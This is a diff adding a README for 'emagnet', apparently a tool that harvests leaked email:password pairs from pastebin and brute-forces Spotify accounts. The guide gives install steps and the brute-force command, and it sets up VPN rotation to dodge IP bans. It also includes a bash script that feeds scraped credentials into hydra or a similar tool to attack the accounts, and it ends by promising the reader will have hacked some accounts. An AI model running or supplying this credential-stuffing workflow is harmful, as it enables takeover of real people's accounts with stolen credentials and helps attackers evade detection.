@@ -1,0 +1,112 @@
+# How to get started with brute forcer for spotify:
+
+#### On GNU/Linux Gentoo wich is the supported distro for emagnet, just do as following:
+
+      emerge --ask eselect-repository
+      eselect repository enable palmer
+      eix-sync;eix-update
+      emerge --ask =dev-libs/libspotify-12.1.51
+      emerge --ask media-libs/portaudio
+
+* Now you are ready to brute force spotify accounts:
+
+      bash emagnet --bruteforce spotify
+
+####  On Ubuntu/Kali/Debian:
+
+      wget -q -O - https://apt.mopidy.com/mopidy.gpg | sudo apt-key add -
+      wget -q -O /etc/apt/sources.list.d/mopidy.list https://apt.mopidy.com/stretch.list
+      sudo apt-get update
+      sudo apt-get install libspotify12 libspotify-dev libportaudio
+
+* Now you are ready to brute force spotify accounts:
+
+      bash emagnet --bruteforce spotify
+
+# How to get VPN running with emagnet..
+
+* Create a folder in /etc/openvpn with your providers name, for example hidemyass:
+
+       mkdir -p /etc/openvpn/hidemyass
+
+* Download the configuration files from the providers homepage and unzip them in above folder. 
+
+*  And here is a overview how it should look alike to have vpn working (don't forget to set provider and vpn to true)
+
+       CountryCode               Name Your Files As Below For Get VPN Running:
+       ........................................................................
+       be = belgium              /etc/openvpn/vpnprovider/vpnprovider.be.ovpn
+       bg = bulgaria             /etc/openvpn/vpnprovider/vpnprovider.bg.ovpn
+       cz = czech republic       /etc/openvpn/vpnprovider/vpnprovider.cz.ovpn
+       dk = denmark              /etc/openvpn/vpnprovider/vpnprovider.dk.ovpn
+       es = spain                /etc/openvpn/vpnprovider/vpnprovider.es.ovpn
+       fi = finland              /etc/openvpn/vpnprovider/vpnprovider.fi.ovpn
+       gb = great britain        /etc/openvpn/vpnprovider/vpnprovider.gb.ovpn
+       gr = greece               /etc/openvpn/vpnprovider/vpnprovider.gr.ovpn
+       hk = hong-kong (.ch)      /etc/openvpn/vpnprovider/vpnprovider.hk.ovpn
+       hu = hungary              /etc/openvpn/vpnprovider/vpnprovider.hu.ovpn
+       it = italy                /etc/openvpn/vpnprovider/vpnprovider.it.ovpn
+       md = moldavia             /etc/openvpn/vpnprovider/vpnprovider.md.ovpn
+       nl = netherlands          /etc/openvpn/vpnprovider/vpnprovider.nl.ovpn
+       no = norway               /etc/openvpn/vpnprovider/vpnprovider.no.ovpn
+       pl = poland               /etc/openvpn/vpnprovider/vpnprovider.pl.ovpn 
+       pt = portugal             /etc/openvpn/vpnprovider/vpnprovider.pt.ovpn
+       ro = romania              /etc/openvpn/vpnprovider/vpnprovider.ro.ovpn
+       se = sweden config nr 1   /etc/openvpn/vpnprovider/vpnprovider.se.ovpn
+       se2 = sweden config nr 2  /etc/openvpn/vpnprovider/vpnprovider.se2.ovpn
+       se3 = sweden config nr 3  /etc/openvpn/vpnprovider/vpnprovider.se3.ovpn
+       se4 = sweden config nr 4  /etc/openvpn/vpnprovider/vpnprovider.se4.ovpn
+       us = united states        /etc/openvpn/vpnprovider/vpnprovider.us.ovpn
+
+* And of course, if this is a new setup then don't forget to add your login file if necessary: 
+
+      for files in ./etc/openvpn/proivder/*; do sed -i 's/auth-user-pass/auth-user-pass login.txt/g' "${files}"; done
+
+
+See VPNCOUNTRYS in emagnet.conf for what countries is available as default and how emagnet reading the files. 
+You can of course edit the countrys to anything else but feel free to get it working on your own then.
+
+If you have two providers or even three as I do, just do exactly as above then but edit VPNPROVIDER2 and 3 for your other provider and same with countries name them after VPNCOUNTRYS2 and 3. Now you can scrape pastebin every second if you want since you will change ip asap you have been banned but please don't do that. Use it with common sense.
+
+# A quick sample script for getting started with a script running beside emagnet: 
+##### Mod it after your needs:
+
+    cat > my-bruteforce-tool.sh <<EOF
+ 
+    #!/bin/bash                               
+    # inotify-tools is required for this sample
+    
+    # Where emagnet.conf is stored so you can read folders
+    . /path/to/emagnet.conf                          
+
+    # Where to place email + passwords we have found wich will be our target
+    HYDRA_TARGETS="/tmp/.emagnet-hydra-targets.txt"          
+
+    # When something happens in emagnet's temp folder  
+    # then search for email+password combos and if something is found
+    # then your command will be triggered and attack the targets.
+    while inotifywait -e modify "${EMAGNETTEMP}"; do
+    PASTEBIN_TARGETS=$(grep -rEiEio "\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,6}\b:...*" "${EMAGNETTEMP}"|awk '{print $1}'| \
+         cut -d: -f2,3|uniq|grep -v ''\|'/'\|'"'\|','\|'<'\|'>'\|'\/'\|'\\'|grep -v '/' > "${HYDRA_TARGETS}")
+
+        # If the target file is empty, then we monitor the dir again
+        # until emagnet download new files otherwise use the prefered tool and attack your targets 
+          if [[ -s "${HYDRA_TARGETS}" ]]; then
+             <add your hydra or prefered tool here>
+          fi
+     done
+    EOF
+ 
+### Change permissions so you are allowed to execute your script:
+    chmod +x my-bruteforce-tool.sh
+
+### Now run your script by:
+    ./my-bruteforce-tool.sh
+
+### And at same time in another window start emagnet by.
+    
+    ./emagnet --emagnet
+
+### Now go spend your time on sensible things, let this setup be up and running for a while and I can guarantee that you have managed to hack some account(s) if there is no problems with your own script. . Now you're a hacker!
+
+#### Before every successful Coder there an even more successful De-coder to understand that code, the easier it is, the better it is. ;)
